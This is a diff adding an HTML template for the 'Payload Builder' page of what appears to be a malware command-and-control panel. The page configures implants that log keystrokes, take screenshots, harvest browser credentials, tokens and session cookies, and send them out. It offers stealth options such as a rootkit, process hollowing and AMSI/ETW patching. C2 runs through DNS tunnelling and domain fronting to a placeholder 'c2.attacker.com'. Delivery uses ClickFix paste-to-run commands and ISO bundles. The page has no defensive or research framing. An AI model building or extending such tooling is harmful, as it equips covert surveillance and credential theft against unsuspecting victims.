@@ -1,0 +1,426 @@
+{% extends "base.html" %}
+
+{% block title %}Payload Builder{% endblock %}
+{% block page_title %}Payload Builder{% endblock %}
+
+{% block content %}
+<div class="page-head">
+    <div>
+        <div class="eyebrow">Deployment</div>
+        <h1>Payload Builder</h1>
+        <p>Compose an agent configuration, preview it, and generate deployable artifacts.</p>
+    </div>
+    <div class="page-head-actions">
+        <a href="/listener" class="btn">Listener Settings</a>
+        <a href="/fleet" class="btn">Fleet</a>
+    </div>
+</div>
+
+<div class="payload-layout">
+    <!-- Form column -->
+    <div>
+        <div class="card" style="padding:14px 16px">
+            <div style="display:flex;align-items:center;justify-content:space-between;gap:10px;flex-wrap:wrap">
+                <div>
+                    <div class="form-label" style="margin:0">Templates</div>
+                    <div class="template-chips" id="templateChips" style="margin-top:7px">
+                        <span class="form-hint">Loading templates...</span>
+                    </div>
+                </div>
+                <div class="input-row" style="min-width:260px">
+                    <input type="text" class="form-input" id="templateNameInput" placeholder="Template name">
+                    <button class="btn" id="saveTemplateBtn">Save Template</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Target -->
+        <details class="form-section" open>
+            <summary>01 · Target &amp; Identity</summary>
+            <div class="form-section-body form-grid">
+                <div class="form-field">
+                    <label class="form-label">Payload name</label>
+                    <input type="text" class="form-input" id="plName" placeholder="e.g. finance-laptop">
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Campaign</label>
+                    <input type="text" class="form-input" id="plCampaign" placeholder="e.g. alpha">
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Tags (comma separated)</label>
+                    <input type="text" class="form-input" id="plTags" placeholder="finance, vip">
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Target OS</label>
+                    <select class="form-select" id="plTargetOs">
+                        <option value="linux">Linux</option>
+                        <option value="darwin">macOS</option>
+                        <option value="windows">Windows</option>
+                    </select>
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Target arch</label>
+                    <input type="text" class="form-input" id="plTargetArch" placeholder="x86_64 / arm64">
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Payload ID</label>
+                    <div class="input-row">
+                        <input type="text" class="form-input" id="plPayloadId" readonly style="font-family:var(--font-mono);font-size:11.5px">
+                        <button class="btn copy-btn" id="regenPayloadIdBtn" title="Generate new ID">Regen</button>
+                    </div>
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Kill date</label>
+                    <input type="date" class="form-input" id="plKillDate">
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Report interval (seconds)</label>
+                    <input type="number" class="form-input" id="plReportInterval" min="1" value="30">
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Build level</label>
+                    <select class="form-select" id="plBuildLevel">
+                        <option value="standard">standard</option>
+                        <option value="hardened">hardened</option>
+                        <option value="maximum">maximum</option>
+                    </select>
+                </div>
+            </div>
+        </details>
+
+        <!-- Listener -->
+        <details class="form-section" open>
+            <summary>02 · Listener &amp; Transport</summary>
+            <div class="form-section-body form-grid">
+                <div class="form-field full">
+                    <label class="form-label">Listener URL</label>
+                    <input type="text" class="form-input" id="plListenerUrl" placeholder="http://listener:8000/ingest" style="font-family:var(--font-mono);font-size:12px">
+                </div>
+                <div class="form-field full">
+                    <label class="form-label">Server public key (base64)</label>
+                    <textarea class="form-textarea" id="plServerKey" rows="2" placeholder="Auto-filled from listener status"></textarea>
+                    <div class="form-hint">Pulled from Listener → Generate Key. Embedded as encryption.e2e.server_public_key.</div>
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Transport method</label>
+                    <select class="form-select" id="plTransportMethod">
+                        <option value="http">HTTP</option>
+                        <option value="websocket">WebSocket</option>
+                        <option value="dns">DNS tunnel</option>
+                        <option value="https_covert">HTTPS covert</option>
+                        <option value="domain_fronting">Domain fronting</option>
+                        <option value="email">Email</option>
+                        <option value="telegram">Telegram</option>
+                    </select>
+                </div>
+                <div class="form-field">
+                    <label class="form-label">Failover methods (comma separated)</label>
+                    <input type="text" class="form-input" id="plFailover" placeholder="dns, email">
+                </div>
+            </div>
+        </details>
+
+        <!-- Capture -->
+        <details class="form-section">
+            <summary>03 · Capture Modules</summary>
+            <div class="form-section-body">
+                <div class="check-grid">
+                    <label class="check-row"><input type="checkbox" id="cap_keyboard"> Keyboard</label>
+                    <label class="check-row"><input type="checkbox" id="cap_mouse"> Mouse</label>
+                    <label class="check-row"><input type="checkbox" id="cap_screenshot" checked> Screenshot</label>
+                    <label class="check-row"><input type="checkbox" id="cap_clipboard"> Clipboard</label>
+                    <label class="check-row"><input type="checkbox" id="cap_window"> Window</label>
+                    <label class="check-row"><input type="checkbox" id="cap_audio"> Audio</label>
+                </div>
+                <div class="form-grid-3" style="margin-top:14px">
+                    <div class="form-field">
+                        <label class="form-label">Screenshot quality</label>
+                        <input type="number" class="form-input" id="cap_screenshot_quality" min="1" max="100" value="80">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Clipboard poll (s)</label>
+                        <input type="number" class="form-input" id="cap_clipboard_interval" min="1" value="5">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Window poll (s)</label>
+                        <input type="number" class="form-input" id="cap_window_interval" min="1" value="2">
+                    </div>
+                </div>
+            </div>
+        </details>
+
+        <!-- Stealth -->
+        <details class="form-section">
+            <summary>04 · Stealth</summary>
+            <div class="form-section-body">
+                <div class="form-grid">
+                    <div class="form-field">
+                        <label class="form-label">Stealth level</label>
+                        <select class="form-select" id="stLevel">
+                            <option value="off">off</option>
+                            <option value="low">low</option>
+                            <option value="medium">medium</option>
+                            <option value="high">high</option>
+                            <option value="maximum">maximum</option>
+                        </select>
+                    </div>
+                </div>
+                <div class="check-grid" style="margin-top:14px">
+                    <label class="check-row"><input type="checkbox" id="st_process_mask"> Process mask</label>
+                    <label class="check-row"><input type="checkbox" id="st_fs_cloak"> FS cloak</label>
+                    <label class="check-row"><input type="checkbox" id="st_log_control"> Log control</label>
+                    <label class="check-row"><input type="checkbox" id="st_detection_awareness"> Detection awareness</label>
+                    <label class="check-row"><input type="checkbox" id="st_network_normalizer"> Network normalizer</label>
+                    <label class="check-row"><input type="checkbox" id="st_memory_cloak"> Memory cloak</label>
+                    <label class="check-row"><input type="checkbox" id="st_image_scrubber"> Image scrubber</label>
+                    <label class="check-row"><input type="checkbox" id="st_env_sanitizer"> Env sanitizer</label>
+                    <label class="check-row"><input type="checkbox" id="st_crash_guard"> Crash guard</label>
+                    <label class="check-row"><input type="checkbox" id="st_hollowing"> Process hollowing</label>
+                    <label class="check-row"><input type="checkbox" id="st_etw"> ETW evasion</label>
+                    <label class="check-row"><input type="checkbox" id="st_rootkit"> Rootkit</label>
+                </div>
+            </div>
+        </details>
+
+        <!-- Harvest -->
+        <details class="form-section">
+            <summary>05 · Harvest</summary>
+            <div class="form-section-body">
+                <div class="check-grid">
+                    <label class="check-row"><input type="checkbox" id="hvEnabled"> Enable harvesting</label>
+                    <label class="check-row"><input type="checkbox" id="hvChangeDetection" checked> Change detection</label>
+                    <label class="check-row"><input type="checkbox" id="hvExfil" checked> Exfiltrate results</label>
+                </div>
+                <div class="form-label" style="margin-top:14px">Sources</div>
+                <div class="check-grid">
+                    <label class="check-row"><input type="checkbox" id="hv_browser_creds" checked> Browser credentials</label>
+                    <label class="check-row"><input type="checkbox" id="hv_keys" checked> Keys &amp; tokens</label>
+                    <label class="check-row"><input type="checkbox" id="hv_browser_data"> Browser data</label>
+                    <label class="check-row"><input type="checkbox" id="hv_session_cookies" checked> Session cookies</label>
+                </div>
+                <div class="form-grid" style="margin-top:14px">
+                    <div class="form-field">
+                        <label class="form-label">Interval (seconds)</label>
+                        <input type="number" class="form-input" id="hvInterval" min="1" value="3600">
+                    </div>
+                </div>
+            </div>
+        </details>
+
+        <!-- Recording -->
+        <details class="form-section">
+            <summary>06 · Session Recording</summary>
+            <div class="form-section-body">
+                <div class="check-grid">
+                    <label class="check-row"><input type="checkbox" id="recEnabled"> Enable recording</label>
+                    <label class="check-row"><input type="checkbox" id="recAutoStart" checked> Auto-start session</label>
+                </div>
+                <div class="form-grid-3" style="margin-top:14px">
+                    <div class="form-field">
+                        <label class="form-label">Idle screenshot (s)</label>
+                        <input type="number" class="form-input" id="recIdle" min="1" value="5">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Screenshot quality</label>
+                        <input type="number" class="form-input" id="recQuality" min="1" max="100" value="70">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Retention (days)</label>
+                        <input type="number" class="form-input" id="recRetention" min="1" value="7">
+                    </div>
+                </div>
+            </div>
+        </details>
+
+        <!-- Fleet -->
+        <details class="form-section">
+            <summary>07 · Fleet</summary>
+            <div class="form-section-body">
+                <div class="check-grid">
+                    <label class="check-row"><input type="checkbox" id="fleetEnabled" checked> Enable fleet control</label>
+                </div>
+                <div class="form-grid" style="margin-top:14px">
+                    <div class="form-field">
+                        <label class="form-label">Controller URL</label>
+                        <input type="text" class="form-input" id="fleetControllerUrl" placeholder="http://dashboard:8080/api/v1/fleet" style="font-family:var(--font-mono);font-size:12px">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Enrollment key</label>
+                        <select class="form-select" id="fleetEnrollmentKey">
+                            <option value="">No enrollment key</option>
+                        </select>
+                    </div>
+                </div>
+                <div class="form-hint">Enrollment keys are managed on the Listener page.</div>
+            </div>
+        </details>
+
+        <!-- Sync -->
+        <details class="form-section">
+            <summary>08 · Sync</summary>
+            <div class="form-section-body">
+                <div class="check-grid">
+                    <label class="check-row"><input type="checkbox" id="syncEnabled" checked> Enable sync engine</label>
+                    <label class="check-row"><input type="checkbox" id="syncCompression" checked> Compression</label>
+                </div>
+                <div class="form-grid-3" style="margin-top:14px">
+                    <div class="form-field">
+                        <label class="form-label">Mode</label>
+                        <select class="form-select" id="syncMode">
+                            <option value="immediate">immediate</option>
+                            <option value="interval">interval</option>
+                            <option value="manual">manual</option>
+                        </select>
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Interval (s)</label>
+                        <input type="number" class="form-input" id="syncInterval" min="1" value="10">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Max batch size</label>
+                        <input type="number" class="form-input" id="syncBatch" min="1" value="50">
+                    </div>
+                </div>
+            </div>
+        </details>
+
+        <!-- Self destruct -->
+        <details class="form-section">
+            <summary>09 · Self-Destruct</summary>
+            <div class="form-section-body">
+                <div class="check-grid">
+                    <label class="check-row"><input type="checkbox" id="sdSecureWipe"> Secure wipe</label>
+                    <label class="check-row"><input type="checkbox" id="sdRemoveService" checked> Remove service</label>
+                    <label class="check-row"><input type="checkbox" id="sdRemoveProgram"> Remove program directory</label>
+                </div>
+            </div>
+        </details>
+
+        <!-- C2 -->
+        <details class="form-section">
+            <summary>10 · C2 Covert Channel</summary>
+            <div class="form-section-body">
+                <div class="check-grid">
+                    <label class="check-row"><input type="checkbox" id="c2Enabled"> Enable C2 beacon</label>
+                </div>
+                <div class="form-grid-3" style="margin-top:14px">
+                    <div class="form-field">
+                        <label class="form-label">Method</label>
+                        <select class="form-select" id="c2Method">
+                            <option value="dns">dns</option>
+                            <option value="https_covert">https_covert</option>
+                            <option value="domain_fronting">domain_fronting</option>
+                        </select>
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Beacon interval (s)</label>
+                        <input type="number" class="form-input" id="c2Interval" min="1" value="60">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">DNS domain</label>
+                        <input type="text" class="form-input" id="c2DnsDomain" placeholder="c2.example.com">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">DNS nameserver</label>
+                        <input type="text" class="form-input" id="c2DnsNameserver" placeholder="8.8.8.8">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">HTTPS covert endpoint</label>
+                        <input type="text" class="form-input" id="c2HttpsEndpoint" placeholder="https://analytics.example.com/collect">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Front domain (SNI)</label>
+                        <input type="text" class="form-input" id="c2DfFrontDomain" placeholder="cdn.example.com">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Real host (Host header)</label>
+                        <input type="text" class="form-input" id="c2DfRealHost" placeholder="c2.attacker.com">
+                    </div>
+                    <div class="form-field">
+                        <label class="form-label">Front path</label>
+                        <input type="text" class="form-input" id="c2DfPath" value="/api/v1/analytics">
+                    </div>
+                </div>
+            </div>
+        </details>
+    </div>
+
+    <!-- Preview / build column -->
+    <div class="payload-side">
+        <div class="card card-elevated">
+            <div class="dash-panel-head">
+                <div>
+                    <h3>YAML Preview</h3>
+                    <div class="card-subtitle">Preview before generating artifacts</div>
+                </div>
+                <button class="btn btn-sm" id="copyYamlBtn">Copy</button>
+            </div>
+            <div class="page-head-actions" style="margin-bottom:12px">
+                <button class="btn btn-primary" id="previewYamlBtn">Preview YAML</button>
+                <span class="form-hint" id="payloadConfigHash" style="margin:0"></span>
+            </div>
+            <pre class="code-preview" id="payloadYamlPreview">Fill the form and click Preview YAML.</pre>
+            <div class="warning-list" id="payloadWarnings" style="display:none"></div>
+        </div>
+
+        <div class="card">
+            <div class="dash-panel-head">
+                <div>
+                    <h3>ClickFix Command</h3>
+                    <div class="card-subtitle">Copyable paste-to-run delivery snippet</div>
+                </div>
+                <button class="btn btn-sm" id="copyClickfixBtn">Copy</button>
+            </div>
+            <pre class="code-preview" id="clickfixCommandPreview" style="max-height:140px">Preview to generate the ClickFix command.</pre>
+        </div>
+
+        <div class="card">
+            <div class="dash-panel-head">
+                <div>
+                    <h3>Generate Artifacts</h3>
+                    <div class="card-subtitle">Config / script are instant; binary uses Nuitka</div>
+                </div>
+            </div>
+            <div class="check-grid">
+                <label class="check-row"><input type="checkbox" id="art_config" checked> config.yaml</label>
+                <label class="check-row"><input type="checkbox" id="art_script" checked> deploy script</label>
+                <label class="check-row"><input type="checkbox" id="art_binary"> binary</label>
+                <label class="check-row"><input type="checkbox" id="art_stub"> staged stub</label>
+                <label class="check-row"><input type="checkbox" id="art_launcher"> in-memory PowerShell launcher (AMSI/ETW patch)</label>
+                <label class="check-row"><input type="checkbox" id="art_clickfix"> ClickFix page</label>
+                <label class="check-row"><input type="checkbox" id="art_iso"> ISO delivery bundle</label>
+            </div>
+            <div class="page-head-actions" style="margin-top:12px">
+                <button class="btn btn-primary" id="generatePayloadBtn">Generate</button>
+                <span class="form-hint" id="generateHint" style="margin:0"></span>
+            </div>
+            <div class="job-progress" id="jobStatusCard" style="display:none">
+                <div class="job-meta"><span id="jobProgressText">Preparing...</span><span id="jobProgressPct">0%</span></div>
+                <div class="job-progress-bar"><div class="job-progress-fill" id="jobProgressFill" style="width:0%"></div></div>
+                <div id="jobResult"></div>
+            </div>
+        </div>
+
+        <div class="card" style="padding:0">
+            <div class="card-header" style="padding:15px 18px;margin-bottom:0;border-bottom:1px solid var(--border);display:flex;justify-content:space-between;align-items:center">
+                <h2 class="card-title">Build History</h2>
+                <button class="btn btn-sm" id="refreshHistoryBtn">Refresh</button>
+            </div>
+            <div class="table-wrapper">
+                <table class="data-table">
+                    <thead>
+                        <tr><th>Name</th><th>Target</th><th>Level</th><th>Artifacts</th><th></th></tr>
+                    </thead>
+                    <tbody id="payloadHistoryBody">
+                        <tr><td colspan="5" class="empty-state-sm">Loading history...</td></tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+    </div>
+</div>
+{% endblock %}
+
+{% block scripts %}
+<script src="/static/js/payload-builder.js"></script>
+{% endblock %}
